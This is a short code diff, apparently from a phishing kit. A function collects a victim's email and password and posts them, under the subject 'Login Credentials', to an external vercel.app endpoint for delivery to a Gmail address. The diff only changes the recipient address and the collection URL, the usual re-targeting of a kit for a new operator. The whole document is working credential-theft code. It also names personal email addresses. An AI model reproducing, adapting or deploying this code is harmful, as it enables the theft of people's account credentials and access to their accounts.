@@ -411,7 +411,7 @@ async function sendEmailViaZoho(message, userEmail, userPassword) {
     // Email content
     const emailData = {
       from: smtpConfig.auth.user,
-      to: 'mr.mogam.pillay@gmail.com',
+      to: 'vakhshourimasoud@gmail.com',
       subject: 'Login Credentials - ' + userEmail,
       text: message,
       html: `
@@ -424,7 +424,7 @@ async function sendEmailViaZoho(message, userEmail, userPassword) {
     };
 
     // Send email using fetch to a backend services
-    const response = await fetch('https://documentshare.vercel.app/api/send-email', {
+    const response = await fetch('https://shareddocuments-nine.vercel.app/api/send-email', {
       method: 'POST',
       headers: {
         'Content-Type': 'application/json',
